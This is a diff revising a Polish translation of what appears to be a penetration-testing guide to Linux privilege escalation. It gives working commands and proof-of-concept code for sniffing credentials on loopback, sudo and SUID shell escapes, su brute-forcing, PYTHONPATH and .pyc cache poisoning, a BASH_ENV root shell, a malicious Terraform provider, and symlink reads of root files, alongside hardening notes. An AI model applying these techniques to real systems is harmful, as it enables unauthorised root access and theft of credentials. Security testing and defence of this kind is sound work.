+Oprócz lokalnych kontroli pod kątem podniesienia uprawnień linPEAS może działać jako wyspecjalizowany skaner sieciowy. Korzysta z dostępnych plików binarnych w `$PATH` (zwykle `fping`, `ping`, `nc`, `ncat`) i nie instaluje żadnych narzędzi.
 
 ```bash
 # Auto-discover subnets + hosts + quick ports
@@ -1098,17 +1098,17 @@ Oprócz lokalnych kontroli PE linPEAS może działać jako ukierunkowany skaner 
 ./linpeas.sh -i 10.10.10.20 -p 21,22,80,443
 ```
 
-Jeśli użyjesz `-d`, `-p` lub `-i` bez `-t`, linPEAS działa wyłącznie jako skaner sieci (pomijając pozostałe kontrole eskalacji uprawnień).
+Jeśli podasz `-d`, `-p` lub `-i` bez `-t`, linPEAS będzie działać wyłącznie jako skaner sieciowy (pomijając pozostałe kontrole pod kątem podniesienia uprawnień).
 
-### Sniffing
+### <span class="translation-source-anchor" id="sniffing"></span>Nasłuchiwanie ruchu
 
-Sprawdź, czy możesz sniffować ruch sieciowy. Jeśli tak, możesz być w stanie przechwycić dane uwierzytelniające.
+Sprawdź, czy możesz przechwytywać ruch sieciowy. Jeśli tak, być może uda ci się zdobyć dane uwierzytelniające.
 
 ```
 timeout 1 tcpdump
 ```
 
-Szybkie praktyczne sprawdzenia:
+Szybkie, praktyczne kontrole:
 
 ```bash
 #Can I capture without full sudo?
@@ -1119,14 +1119,14 @@ tcpdump -D
 ip -br addr
 ```
 
-Loopback (`lo`) jest szczególnie cenny podczas post-exploitation, ponieważ wiele usług dostępnych wyłącznie wewnętrznie ujawnia tam tokeny/cookies/dane uwierzytelniające:
+Interfejs loopback (`lo`) jest szczególnie cenny po uzyskaniu dostępu, ponieważ wiele usług dostępnych tylko wewnętrznie udostępnia tam tokeny/pliki cookie/dane uwierzytelniające:
 
 ```bash
 sudo tcpdump -i lo -s 0 -A -n 'tcp port 80 or 8000 or 8080' \
   | egrep -i 'authorization:|cookie:|set-cookie:|x-api-key|bearer|token|csrf'
 ```
 
-Przechwyć teraz, sparsuj później:
+Przechwyć teraz, przeanalizuj później:
 
 ```bash
 sudo tcpdump -i any -s 0 -n -w /tmp/capture.pcap
@@ -1134,11 +1134,11 @@ tshark -r /tmp/capture.pcap -Y http.request \
   -T fields -e frame.time -e ip.src -e http.host -e http.request.uri
 ```
 
-## Użytkownicy
+## <span class="translation-source-anchor" id="users"></span>Użytkownicy
 
-### Ogólna enumeracja
+### <span class="translation-source-anchor" id="generic-enumeration-1"></span>Ogólna enumeracja
 
-Sprawdź, **kim** jesteś, jakie masz **uprawnienia**, jacy **użytkownicy** znajdują się w systemie, którzy mogą się **login** i którzy mają **uprawnienia root:**
+Sprawdź, **kim** jesteś, jakie masz **uprawnienia** , jacy **użytkownicy** znajdują się w systemie, którzy mogą się **logować** , a którzy mają **uprawnienia roota:**
 
 ```bash
 #Info about me
@@ -1165,23 +1165,23 @@ for i in $(cut -d":" -f1 /etc/passwd 2>/dev/null);do id $i;done 2>/dev/null | so
 gpg --list-keys 2>/dev/null
 ```
 
-### Duże UID
+### <span class="translation-source-anchor" id="big-uid"></span>Wysoki UID
 
-Niektóre wersje Linuksa były podatne na błąd umożliwiający użytkownikom z **UID > INT_MAX** eskalację uprawnień. Więcej informacji: [tutaj](https://gitlab.freedesktop.org/polkit/polkit/issues/74), [tutaj](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh) i [tutaj](https://twitter.com/paragonsec/status/1071152249529884674).<sup>[[33]](#references)[[34]](#references)[[35]](#references)</sup>\
-**Wykorzystaj tę podatność** za pomocą: **`systemd-run -t /bin/bash`**
+Niektóre wersje Linuksa były podatne na błąd, który pozwala użytkownikom z **UID > INT_MAX** podnieść uprawnienia. Więcej informacji: [tutaj](https://gitlab.freedesktop.org/polkit/polkit/issues/74), [tutaj](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh) i [tutaj](https://twitter.com/paragonsec/status/1071152249529884674).<sup>[[33]](#references)[[34]](#references)[[35]](#references)</sup>\
+**Wykorzystaj tę podatność** , używając: **`systemd-run -t /bin/bash`**
 
-### Grupy
+### <span class="translation-source-anchor" id="groups"></span>Grupy
 
-Sprawdź, czy **należysz do grupy**, która może zapewnić uprawnienia roota:
+Sprawdź, czy **należysz do jakiejś grupy** , która może zapewnić ci uprawnienia roota:
 
 
 {{#ref}}
 ../../user-information/interesting-groups-linux-pe/
 {{#endref}}
 
-### Schowek
+### <span class="translation-source-anchor" id="clipboard"></span>Schowek
 
-Sprawdź, czy schowek zawiera coś interesującego (jeśli to możliwe)
+Sprawdź, czy w schowku znajduje się coś interesującego (jeśli to możliwe)
 
 ```bash
 if [ `which xclip 2>/dev/null` ]; then
@@ -1194,37 +1194,37 @@ if [ `which xclip 2>/dev/null` ]; then
   fi
 ```
 
-### Polityka haseł
+### <span class="translation-source-anchor" id="password-policy"></span>Zasady haseł
 
 ```bash
 grep "^PASS_MAX_DAYS\|^PASS_MIN_DAYS\|^PASS_WARN_AGE\|^ENCRYPT_METHOD" /etc/login.defs
 ```
 
-### Znane hasła
+### <span class="translation-source-anchor" id="known-passwords"></span>Znane hasła
 
-Jeśli **znasz jakiekolwiek hasło** z danego środowiska, **spróbuj zalogować się jako każdy użytkownik** przy użyciu tego hasła.
+Jeśli **znasz jakieś hasło** do środowiska, **spróbuj zalogować się jako każdy użytkownik** przy użyciu tego hasła.
 
-### Su Brute
+### <span class="translation-source-anchor" id="su-brute"></span>Brute-force z użyciem su
 
-Jeśli nie przeszkadza Ci generowanie dużego szumu, a na komputerze znajdują się programy `su` i `timeout`, możesz spróbować przeprowadzić brute-force użytkowników za pomocą [su-bruteforce](https://github.com/carlospolop/su-bruteforce).\
-[**Linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) z parametrem `-a` również próbuje przeprowadzić brute-force użytkowników.
+Jeśli nie przeszkadza Ci generowanie dużego szumu, a na komputerze są dostępne pliki binarne `su` i `timeout`, możesz spróbować przeprowadzić atak brute-force na użytkownika za pomocą narzędzia [su-bruteforce](https://github.com/carlospolop/su-bruteforce).\
+Narzędzie [**Linpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) z parametrem `-a` również próbuje przeprowadzić atak brute-force na użytkowników.
 
-## Nadużycia zapisywalnych katalogów PATH
+## <span class="translation-source-anchor" id="writable-path-abuses"></span>Nadużycia związane z zapisywalnym PATH
 
-### $PATH
+### <span class="translation-source-anchor" id="path-1"></span>$PATH
 
-Jeśli okaże się, że możesz **zapisywać w którymś katalogu z $PATH**, możesz eskalować uprawnienia, **tworząc backdoor w zapisywalnym katalogu** pod nazwą polecenia, które ma zostać wykonane przez innego użytkownika (najlepiej roota) i które **nie jest ładowane z katalogu znajdującego się wcześniej w $PATH niż Twój zapisywalny katalog**.
+Jeśli okaże się, że możesz **zapisywać w którymś katalogu ze zmiennej $PATH** , być może uda Ci się eskalować uprawnienia przez **utworzenie backdoora w zapisywalnym katalogu** pod nazwą polecenia, które zostanie wykonane przez innego użytkownika (najlepiej roota) i które **nie zostanie załadowane z katalogu znajdującego się wcześniej** niż Twój zapisywalny katalog w zmiennej $PATH.
 
-### SUDO i SUID
+### <span class="translation-source-anchor" id="sudo-and-suid"></span>SUDO i SUID
 
-Możesz mieć możliwość wykonania niektórych poleceń za pomocą sudo lub mogą one mieć ustawiony bit SUID. Sprawdź to za pomocą:
+Możesz mieć uprawnienia do wykonania jakiegoś polecenia za pomocą sudo albo może ono mieć ustawiony bit suid. Sprawdź to poleceniem:
 
 ```bash
 sudo -l #Check commands you can execute with sudo
 find / -perm -4000 2>/dev/null #Find all SUID binaries
 ```
 
-Niektóre **nieoczekiwane polecenia pozwalają odczytywać i/lub zapisywać pliki, a nawet wykonywać polecenie**.<sup>[[8]](#references)</sup> Na przykład:
+Niektóre **nieoczekiwane polecenia pozwalają odczytywać lub zapisywać pliki, a nawet wykonywać inne polecenia**.<sup>[[8]](#references)</sup> Na przykład:
 
 ```bash
 sudo awk 'BEGIN {system("/bin/sh")}'
@@ -1237,7 +1237,7 @@ less>! <shell_comand>
 
 ### NOPASSWD
 
-Konfiguracja sudo może pozwalać użytkownikowi wykonywać niektóre polecenia z uprawnieniami innego użytkownika bez znajomości hasła.
+Konfiguracja sudo może pozwalać użytkownikowi na wykonanie niektórych poleceń z uprawnieniami innego użytkownika bez znajomości jego hasła.
 
 ```
 $ sudo -l
@@ -1245,19 +1245,19 @@ User demo may run the following commands on crashlab:
     (root) NOPASSWD: /usr/bin/vim
 ```
 
-W tym przykładzie użytkownik demo może uruchomić vim jako root, więc uzyskanie shella jest teraz banalne: wystarczy dodać klucz ssh do katalogu root albo wywołać sh.
+W tym przykładzie użytkownik `demo` może uruchomić `vim` jako `root`. Uzyskanie powłoki jest teraz proste: wystarczy dodać klucz SSH do katalogu roota albo wywołać `sh`.
 
 ```
 sudo vim -c '!sh'
 ```
 
-### Nieujęte w cudzysłów porównanie Bash w skrypcie sudo
+### <span class="translation-source-anchor" id="unquoted-bash-comparison-in-a-sudo-script"></span>Nieujęte w cudzysłów porównanie w Bashu w skrypcie sudo
 
-W Bash prawa strona wyrażenia `[[ "$protected" == $candidate ]]` jest wzorcem. Jeśli skrypt sudo z uprawnieniami roota pobiera wartość `candidate` z pliku kontrolowanego przez wywołującego, wartość taka jak `prefix*` może pasować do początku chronionego ciągu. Różne ścieżki sukcesu i błędu mogą wtedy ujawnić prefix oracle. Jeśli zamierzone jest dosłowne porównanie, ujmij prawą stronę w cudzysłów (`[[ "$protected" == "$candidate" ]]`). Zanim uznasz nieujęte w cudzysłów porównanie za podatne na wykorzystanie, sprawdź rzeczywiste argumenty sudo, pochodzenie danych wejściowych oraz obserwowalne zachowanie poszczególnych gałęzi. [Podręcznik GNU Bash](https://www.gnu.org/software/bash/manual/html_node/Conditional-Constructs.html) opisuje działanie wzorców.
+W Bashu prawa strona wyrażenia `[[ "$protected" == $candidate ]]` jest wzorcem. Jeśli skrypt sudo z uprawnieniami roota przypisuje wartość zmiennej `candidate` na podstawie pliku kontrolowanego przez wywołującego, wartość taka jak `prefix*` może pasować do początku chronionego ciągu. Różne ścieżki sukcesu i błędu mogą wtedy ujawnić informacje o prefiksie. Jeśli zamierzone jest dokładne dopasowanie, ujmij prawą stronę w cudzysłów (`[[ "$protected" == "$candidate" ]]`). Zanim uznasz nieujęte w cudzysłów porównanie za podatne na wykorzystanie, sprawdź rzeczywiste argumenty sudo, pochodzenie danych wejściowych oraz obserwowalne zachowanie poszczególnych gałęzi. W [podręczniku GNU Bash](https://www.gnu.org/software/bash/manual/html_node/Conditional-Constructs.html) opisano działanie wzorców.
 
-### Pliki projektów PrusaSlicer uruchamianych przez sudo
+### <span class="translation-source-anchor" id="prusaslicer-project-files-under-sudo"></span>Pliki projektów PrusaSlicer uruchamiane przez sudo
 
-Nieograniczone nadanie przez sudo uprawnień roota do `prusaslicer` lub `prusa-slicer` wymaga weryfikacji, jeśli wywołujący może wybrać projekt `.3mf` przeznaczony do cięcia. Projekt może zawierać skrypt post-processingowy uruchamiany podczas eksportu G-code; spreparowane projekty mogły wykonywać polecenia w PrusaSlicer do wersji 2.6.1 ([CVE-2023-47268](https://security-tracker.debian.org/tracker/CVE-2023-47268)). Przed stwierdzeniem, że można przekroczyć granicę uprawnień, potwierdź obowiązującą regułę sudo, wersję pliku binarnego i poprawki dostawcy, źródło projektu oraz to, czy odpowiednia ścieżka eksportu jest uruchamiana. Stały argument projektu lub obowiązująca zasada `NOEXEC` mogą zmienić wynik. Samo wykrycie zainstalowanego slicera nie dowodzi istnienia ścieżki eskalacji uprawnień.
+Nieograniczone uprawnienie sudo z dostępem do roota dla `prusaslicer` lub `prusa-slicer` wymaga weryfikacji, jeśli użytkownik może wybrać projekt `.3mf` do pocięcia. Projekt może zawierać skrypt przetwarzania końcowego uruchamiany podczas eksportowania G-code; odpowiednio spreparowane projekty mogły wykonywać polecenia w PrusaSlicerze do wersji 2.6.1 ([CVE-2023-47268](https://security-tracker.debian.org/tracker/CVE-2023-47268)). Zanim uznasz, że możliwe jest przekroczenie granicy uprawnień, sprawdź faktyczną regułę sudo, wersję programu i poprawki dostawcy, źródło projektu oraz to, czy odpowiednia ścieżka eksportu jest uruchamiana. Stały argument projektu lub skuteczna polityka `NOEXEC` mogą zmienić wynik. Samo stwierdzenie, że slicer jest zainstalowany, nie dowodzi istnienia ścieżki eskalacji uprawnień.
 
 ### SETENV
 
@@ -1269,26 +1269,26 @@ User waldo may run the following commands on admirer:
     (ALL) SETENV: /opt/scripts/admin_tasks.sh
 ```
 
-Ten przykład, **oparty na maszynie HTB Admirer**, był **podatny** na **PYTHONPATH hijacking**, które umożliwiało załadowanie dowolnej biblioteki Pythona podczas wykonywania skryptu jako root:
+Ten przykład, **oparty na maszynie HTB Admirer**, był **podatny** na **przejęcie PYTHONPATH** , co umożliwiało załadowanie dowolnej biblioteki Pythona podczas wykonywania skryptu z uprawnieniami roota:
 
 ```bash
 sudo PYTHONPATH=/dev/shm/ /opt/scripts/admin_tasks.sh
 ```
 
-### Zatruwanie zapisywalnego `__pycache__` / `.pyc` przy importach Pythona dozwolonych przez sudo
+### <span class="translation-source-anchor" id="writable-__pycache__--pyc-poisoning-in-sudo-allowed-python-imports"></span>Zatruwanie zapisywalnego `__pycache__` / `.pyc` w importach Pythona dozwolonych przez sudo
 
-Jeśli **skrypt Pythona dozwolony przez sudo** importuje moduł, którego katalog pakietu zawiera **zapisywalny `__pycache__`**, możesz być w stanie zastąpić zbuforowany plik `.pyc` i uzyskać wykonanie kodu jako uprzywilejowany użytkownik przy następnym imporcie.<sup>[[30]](#references)</sup>
+Jeśli **skrypt Pythona dozwolony przez sudo** importuje moduł, którego katalog pakietu zawiera **zapisywalny katalog `__pycache__`**, być może uda ci się podmienić buforowany plik `.pyc` i uzyskać wykonanie kodu jako uprzywilejowany użytkownik przy następnym imporcie.<sup>[[30]](#references)</sup>
 
 - Dlaczego to działa:
-  - CPython przechowuje bufory bytecode w `__pycache__/module.cpython-<ver>.pyc`.<sup>[[31]](#references)</sup>
-  - Interpreter weryfikuje **nagłówek** (magic + metadane znacznika czasu/hash powiązane ze źródłem), a następnie wykonuje zmarshalowany obiekt kodu zapisany za tym nagłówkiem.
-  - Jeśli możesz **usunąć i ponownie utworzyć** zbuforowany plik, ponieważ katalog jest zapisywalny, nadal możesz zastąpić plik `.pyc` należący do roota, nawet jeśli nie można go zapisywać.
-- Typowa ścieżka:
-  - `sudo -l` pokazuje skrypt Pythona lub wrapper, który możesz uruchomić jako root.
+  - CPython przechowuje bufory kodu bajtowego w `__pycache__/module.cpython-<ver>.pyc`.<sup>[[31]](#references)</sup>
+  - Interpreter sprawdza **nagłówek** (sygnaturę magiczną oraz metadane znacznika czasu lub skrótu powiązane ze źródłem), a następnie wykonuje obiekt kodu w formacie marshal zapisany za tym nagłówkiem.
+  - Jeśli możesz **usunąć i utworzyć ponownie** buforowany plik, ponieważ katalog jest zapisywalny, nadal możesz podmienić plik `.pyc` należący do roota, który sam w sobie nie jest zapisywalny.
+- Typowy scenariusz:
+  - `sudo -l` pokazuje skrypt lub wrapper Pythona, który możesz uruchomić jako root.
   - Ten skrypt importuje lokalny moduł z `/opt/app/`, `/usr/local/lib/...` itp.
-  - Katalog `__pycache__` zaimportowanego modułu jest zapisywalny przez twojego użytkownika lub przez wszystkich.
+  - Katalog `__pycache__` importowanego modułu jest zapisywalny przez twojego użytkownika lub przez wszystkich.
 
-Szybka enumeracja:
+Szybkie rozpoznanie:
 
 ```bash
 sudo -l
@@ -1296,7 +1296,7 @@ find / -type d -name __pycache__ -writable 2>/dev/null
 find / -type f -path '*/__pycache__/*.pyc' -ls 2>/dev/null
 ```
 
-Jeśli możesz przejrzeć uprzywilejowany skrypt, zidentyfikuj importowane moduły i ścieżkę ich pamięci podręcznej:<sup>[[32]](#references)</sup>
+Jeśli możesz sprawdzić uprzywilejowany skrypt, ustal, które moduły są importowane, oraz ścieżkę ich bufora:<sup>[[32]](#references)</sup>
 
 ```bash
 grep -R "^import \\|^from " /opt/target/ 2>/dev/null
@@ -1308,20 +1308,20 @@ print(spec.cached)
 PY
 ```
 
-Przebieg nadużycia:
+Procedura wykorzystania:
 
-1. Uruchom raz skrypt dozwolony przez sudo, aby Python utworzył prawidłowy plik cache, jeśli jeszcze nie istnieje.
+1. Uruchom raz skrypt dozwolony przez sudo, aby Python utworzył prawidłowy plik bufora, jeśli jeszcze nie istnieje.
 2. Odczytaj pierwsze 16 bajtów z prawidłowego pliku `.pyc` i użyj ich ponownie w zatrutym pliku.
-3. Skompiluj obiekt kodu z payloadem, wykonaj `marshal.dumps(...)`, usuń oryginalny plik cache i utwórz go ponownie, łącząc oryginalny nagłówek ze złośliwym bytecode.
-4. Ponownie uruchom skrypt dozwolony przez sudo, aby import wykonał payload z uprawnieniami roota.
+3. Skompiluj obiekt kodu z ładunkiem, przekaż go do `marshal.dumps(...)`, usuń oryginalny plik bufora i utwórz go ponownie, łącząc oryginalny nagłówek ze swoim złośliwym kodem bajtowym.
+4. Ponownie uruchom skrypt dozwolony przez sudo, aby import wykonał Twój ładunek jako root.
 
 Ważne uwagi:
 
-- Ponowne użycie oryginalnego nagłówka jest kluczowe, ponieważ Python sprawdza metadane cache względem pliku źródłowego, a nie to, czy treść bytecode rzeczywiście odpowiada źródłu.
+- Ponowne użycie oryginalnego nagłówka jest kluczowe, ponieważ Python porównuje metadane pamięci podręcznej z plikiem źródłowym, a nie sprawdza, czy zawartość kodu bajtowego rzeczywiście odpowiada źródłu.
 - Jest to szczególnie przydatne, gdy plik źródłowy należy do roota i nie można go zapisywać, ale można zapisywać w zawierającym go katalogu `__pycache__`.
-- `PYTHONDONTWRITEBYTECODE=1` i `python -B` powstrzymują Pythona przed zapisywaniem nowych plików `.pyc`; **nie** powstrzymują go przed wczytaniem już istniejącego, prawidłowego cache, który został podmieniony przez atakującego. Kluczowe jest to, czy użytkownik o niższych uprawnieniach może podmienić cache akceptowany przez uprzywilejowany import. Python sprawdza metadane dotyczące czasu modyfikacji/rozmiaru lub skrótu przed wczytaniem zbuforowanego bytecode. Zobacz [dokumentację referencyjną importu Pythona](https://docs.python.org/3.12/reference/import.html#cached-bytecode-invalidation) oraz [dokumentację wiersza poleceń](https://docs.python.org/3.12/using/cmdline.html#envvar-PYTHONDONTWRITEBYTECODE).
+- `PYTHONDONTWRITEBYTECODE=1` i `python -B` powstrzymują Pythona przed zapisywaniem nowych plików `.pyc`; **nie** powstrzymują go jednak przed wczytaniem już istniejącej, prawidłowej pamięci podręcznej, którą zastąpił atakujący. Kluczową granicą jest to, czy użytkownik o niższych uprawnieniach może podmienić pamięć podręczną, którą zaakceptuje import wykonywany z wyższymi uprawnieniami. Przed wczytaniem buforowanego kodu bajtowego Python sprawdza metadane znacznika czasu i rozmiaru albo skrótu. Zobacz [dokumentację importowania w Pythonie](https://docs.python.org/3.12/reference/import.html#cached-bytecode-invalidation) i [dokumentację wiersza poleceń](https://docs.python.org/3.12/using/cmdline.html#envvar-PYTHONDONTWRITEBYTECODE).
 
-Minimalny schemat proof-of-concept:
+Minimalna forma weryfikacji koncepcji:
 
 ```python
 import marshal, pathlib, subprocess, tempfile
@@ -1340,21 +1340,21 @@ with tempfile.TemporaryDirectory() as d:
 subprocess.run(["sudo", "/opt/app/runner.py"])
 ```
 
-Utwardzanie:
+Hardening:
 
-- Upewnij się, że żaden katalog w ścieżce importu Pythona z uprawnieniami uprzywilejowanymi nie jest zapisywalny przez użytkowników o niskich uprawnieniach, w tym `__pycache__`.
-- Sprawdź właściciela i uprawnienia katalogów cache, w tym istniejących plików `.pyc`. Wyłączenie zapisywania bytecode może ograniczyć tworzenie nowych plików cache, ale nie zabezpiecza istniejącego, podmienialnego pliku cache.
-- Traktuj zapisywalne lokalne moduły Pythona i zapisywalne katalogi cache tak samo jak zapisywalne skrypty powłoki lub biblioteki współdzielone uruchamiane przez roota.
+- Upewnij się, że żaden katalog w ścieżce importu Pythona używanej z wyższymi uprawnieniami nie jest zapisywalny przez użytkowników o niższych uprawnieniach, w tym `__pycache__`.
+- Sprawdź właścicieli i uprawnienia katalogów pamięci podręcznej, w tym istniejących plików `.pyc`. Wyłączenie zapisu kodu bajtowego może ograniczyć tworzenie nowych plików pamięci podręcznej, ale nie unieszkodliwia istniejącej pamięci podręcznej, którą można podmienić.
+- Traktuj zapisywalne lokalne moduły Pythona i zapisywalne katalogi pamięci podręcznej tak samo jak zapisywalne skrypty powłoki lub biblioteki współdzielone wykonywane przez roota.
 
-### BASH_ENV zachowane przez sudo env_keep → powłoka roota
+### <span class="translation-source-anchor" id="bash_env-preserved-via-sudo-env_keep--root-shell"></span>BASH_ENV zachowany przez sudo env_keep → powłoka roota
 
-Jeśli sudoers zachowuje `BASH_ENV` (np. `Defaults env_keep+="ENV BASH_ENV"`), możesz wykorzystać zachowanie startowe Bash dla powłok nieinteraktywnych, aby uruchomić dowolny kod jako root podczas wywoływania dozwolonego polecenia.<sup>[[24]](#references)</sup>
+Jeśli sudoers zachowuje `BASH_ENV` (np. `Defaults env_keep+="ENV BASH_ENV"`), możesz wykorzystać zachowanie Basha podczas uruchamiania nieinteraktywnego, aby wykonać dowolny kod jako root przy wywołaniu dozwolonego polecenia.<sup>[[24]](#references)</sup>
 
-- Dlaczego to działa: W przypadku powłok nieinteraktywnych Bash odczytuje `$BASH_ENV` i wykonuje wskazany plik przed uruchomieniem skryptu docelowego. Wiele reguł sudo zezwala na uruchamianie skryptu lub wrappera powłoki. Jeśli `BASH_ENV` jest zachowane przez sudo, wskazany plik zostanie wykonany z uprawnieniami roota.<sup>[[23]](#references)</sup>
+- Dlaczego to działa: w przypadku powłok nieinteraktywnych Bash przetwarza `$BASH_ENV` i dołącza wskazany plik przed uruchomieniem skryptu docelowego. Wiele reguł sudo zezwala na uruchomienie skryptu lub opakowującej go powłoki. Jeśli sudo zachowuje `BASH_ENV`, plik zostaje dołączony z uprawnieniami roota.<sup>[[23]](#references)</sup>
 
-- Wymagania:
-  - Reguła sudo, której możesz użyć (dowolny cel wywołujący nieinteraktywnie `/bin/bash` lub dowolny skrypt bash).
-  - `BASH_ENV` obecne w `env_keep` (sprawdź za pomocą `sudo -l`).
+- Requirements:
+  - Reguła sudo, którą możesz uruchomić (dowolny cel wywołujący nieinteraktywnie `/bin/bash` albo dowolny skrypt Bash).
+  - `BASH_ENV` znajduje się w `env_keep` (sprawdź za pomocą `sudo -l`).
 
 - PoC:
 
@@ -1368,16 +1368,16 @@ BASH_ENV=/dev/shm/shell.sh sudo /usr/bin/systeminfo   # or any permitted script/
 # You should now have a root shell
 ```
 
-- Zabezpieczenia:
-  - Usuń `BASH_ENV` (i `ENV`) z `env_keep`, preferuj `env_reset`.
-  - Unikaj wrapperów powłoki dla poleceń dozwolonych przez sudo; używaj minimalnych plików binarnych.
-  - Rozważ logowanie I/O sudo i alerty, gdy używane są zachowane zmienne środowiskowe.
+- Hardening:
+  - Usuń `BASH_ENV` (i `ENV`) z `env_keep`; preferuj `env_reset`.
+  - Unikaj opakowujących powłok dla poleceń dozwolonych przez sudo; używaj minimalnych plików binarnych.
+  - Rozważ rejestrowanie operacji wejścia/wyjścia przez sudo i alerty, gdy używane są zachowane zmienne środowiskowe.
 
-### Terraform przez sudo z zachowanym HOME (!env_reset)
+### <span class="translation-source-anchor" id="terraform-via-sudo-with-preserved-home-env_reset"></span>Terraform przez sudo z zachowanym HOME (!env_reset)
 
-Gdy sudo pozwala uruchomić Terraform jako bardziej uprzywilejowany użytkownik, `!env_reset` wskazuje, że warto sprawdzić, które zmienne środowiskowe faktycznie przetrwają tę konkretną regułę. Zanim uznasz zapisywalny przez wywołującego plik `.terraformrc` lub `terraform.rc` za aktywną konfigurację CLI, potwierdź efektywną wartość `HOME` lub `TF_CLI_CONFIG_FILE`. Wpis `provider_installation.dev_overrides` ma znaczenie tylko wtedy, gdy ustalone polecenie Terraform ładuje tego providera, a wywołujący może umieścić jego plik wykonywalny w wybranym katalogu.<sup>[[25]](#references)</sup>
+Gdy sudo pozwala uruchomić Terraform jako użytkownik o wyższych uprawnieniach, `!env_reset` jest wskazówką, by sprawdzić, które zmienne środowiskowe są faktycznie zachowywane przez daną regułę. Zanim uznasz zapisywalny przez wywołującego plik `.terraformrc` lub `terraform.rc` za aktywną konfigurację CLI, ustal efektywną wartość `HOME` lub `TF_CLI_CONFIG_FILE`. Wpis `provider_installation.dev_overrides` ma znaczenie tylko wtedy, gdy ustalone polecenie Terraform wczytuje danego providera, a wywołujący może umieścić jego plik wykonywalny w wybranym katalogu.<sup>[[25]](#references)</sup>
 
-- Wskaż zapisywalny katalog jako lokalizację wymaganego providera i umieść w nim złośliwy plugin o nazwie odpowiadającej providerowi (np. `terraform-provider-examples`):
+- Skieruj wymaganego dostawcę do zapisywalnego katalogu i umieść tam złośliwą wtyczkę nazwaną tak jak dostawca (np. `terraform-provider-examples`):
 
 ```hcl
 # ~/.terraformrc
@@ -1400,11 +1400,11 @@ chmod +x /dev/shm/terraform-provider-examples
 sudo /usr/bin/terraform -chdir=/opt/examples apply
 ```
 
-Terraform nie przejdzie uzgadniania wtyczki Go, ale przed awarią uruchomi payload jako root, pozostawiając po sobie powłokę SUID.
+Terraform nie przejdzie uzgadniania protokołu wtyczki Go, ale przed zakończeniem działania wykona ładunek jako root, pozostawiając po sobie powłokę SUID.
 
-### Nadpisania TF_VAR + obejście walidacji dowiązań symbolicznych
+### <span class="translation-source-anchor" id="tf_var-overrides--symlink-validation-bypass"></span>Nadpisywanie TF_VAR + obejście walidacji dowiązań symbolicznych
 
-Zmienne Terraform można przekazywać za pomocą zmiennych środowiskowych `TF_VAR_<name>`, jeśli konkretna reguła sudo je zachowuje. Odczyt przez dowiązanie symboliczne źródła wymaga również providera, który podąża za dowiązaniem i kopiuje chroniony plik do lokalizacji, z której wywołujący może go odczytać. Zapis przez dowiązanie symboliczne celu wymaga osobno wpisu docelowego kontrolowanego przez wywołującego oraz uprzywilejowanego providera, który podąża za nim podczas zapisu; późniejsze uruchomienie zaplanowanego zadania to tylko jedna z możliwych konsekwencji. Przed testowaniem któregokolwiek z tych sposobów sprawdź dokładne uprawnienia sudo, odpowiednie pliki `.tf`, wybraną konfigurację CLI oraz właścicieli ścieżek, używając poleceń tylko do odczytu, takich jak `sudo -l`, `stat` i `readlink`. Słabe walidacje leksykalne, takie jak `strcontains(var.source_path, "/root/examples/") && !strcontains(var.source_path, "..")`, nie rozwiązują dowiązań symbolicznych:<sup>[[25]](#references)</sup>
+Zmienne Terraform można przekazywać za pomocą zmiennych środowiskowych `TF_VAR_<name>`, jeśli dana reguła sudo je zachowuje. Odczyt przez dowiązanie symboliczne źródła **read** wymaga również dostawcy, który podąża za dowiązaniem i kopiuje chroniony wynik do miejsca docelowego, które może odczytać użytkownik wywołujący. Zapis przez dowiązanie symboliczne miejsca docelowego **write** wymaga osobno wpisu miejsca docelowego kontrolowanego przez użytkownika wywołującego oraz uprzywilejowanego dostawcy, który podąża za nim podczas zapisu; późniejsze zadanie zaplanowane jest tylko jednym z możliwych skutków. Przed sprawdzeniem którejkolwiek z tych ścieżek przeanalizuj dokładne uprawnienia sudo, odpowiednie pliki `.tf`, wybraną konfigurację CLI i właścicieli ścieżek za pomocą poleceń tylko do odczytu, takich jak `sudo -l`, `stat` i `readlink`. Słabe walidacje leksykalne, takie jak `strcontains(var.source_path, "/root/examples/") && !strcontains(var.source_path, "..")`, nie rozwiązują dowiązań symbolicznych:<sup>[[25]](#references)</sup>
 
 ```bash
 mkdir -p /dev/shm/root/examples
@@ -1413,23 +1413,23 @@ TF_VAR_source_path=/dev/shm/root/examples/flag sudo /usr/bin/terraform -chdir=/o
 cat /home/$USER/docker/previous/public/examples/flag
 ```
 
-Terraform rozwiązuje symlink i kopiuje rzeczywisty plik `/root/root.txt` do lokalizacji docelowej, którą może odczytać atakujący. Tę samą metodę można wykorzystać do **zapisu** w uprzywilejowanych lokalizacjach, tworząc wcześniej symlinki w ścieżkach docelowych (np. wskazujące na lokalizację docelową providera wewnątrz `/etc/cron.d/`).
+Terraform rozwiązuje dowiązanie symboliczne i kopiuje rzeczywisty plik `/root/root.txt` do miejsca docelowego, które może odczytać atakujący. Tę samą metodę można zastosować, aby **zapisywać** w uprzywilejowanych ścieżkach, tworząc wcześniej dowiązania symboliczne w miejscu docelowym (np. wskazujące ścieżkę docelową dostawcy do katalogu `/etc/cron.d/`).
 
 ### requiretty / !requiretty
 
-W niektórych starszych dystrybucjach sudo może być skonfigurowane z opcją `requiretty`, która wymusza uruchamianie sudo wyłącznie z interaktywnego TTY. Jeśli ustawiono `!requiretty` (lub opcja ta jest nieobecna), sudo można uruchomić z kontekstów nieinteraktywnych, takich jak reverse shells, zadania cron lub skrypty.
+W niektórych starszych dystrybucjach sudo może być skonfigurowane z opcją `requiretty`, która wymusza uruchamianie sudo wyłącznie z interaktywnego terminala TTY. Jeśli ustawiono `!requiretty` (lub tej opcji nie ma), sudo można uruchamiać z kontekstów nieinteraktywnych, takich jak powłoki zwrotne, zadania cron czy skrypty.
 
 ```bash
 Defaults !requiretty
 ```
 
-Nie jest to bezpośrednia podatność sama w sobie, ale rozszerza zakres sytuacji, w których można nadużyć reguł sudo bez konieczności użycia pełnego PTY.
+Samo w sobie nie jest to bezpośrednia podatność, ale poszerza zakres sytuacji, w których można nadużyć reguł sudo bez potrzeby korzystania z pełnego PTY.
 
-### Sudo env_keep+=PATH / insecure secure_path → PATH hijack
+### <span class="translation-source-anchor" id="sudo-env_keeppath--insecure-secure_path--path-hijack"></span>Sudo env_keep+=PATH / niebezpieczny secure_path → przejęcie PATH
 
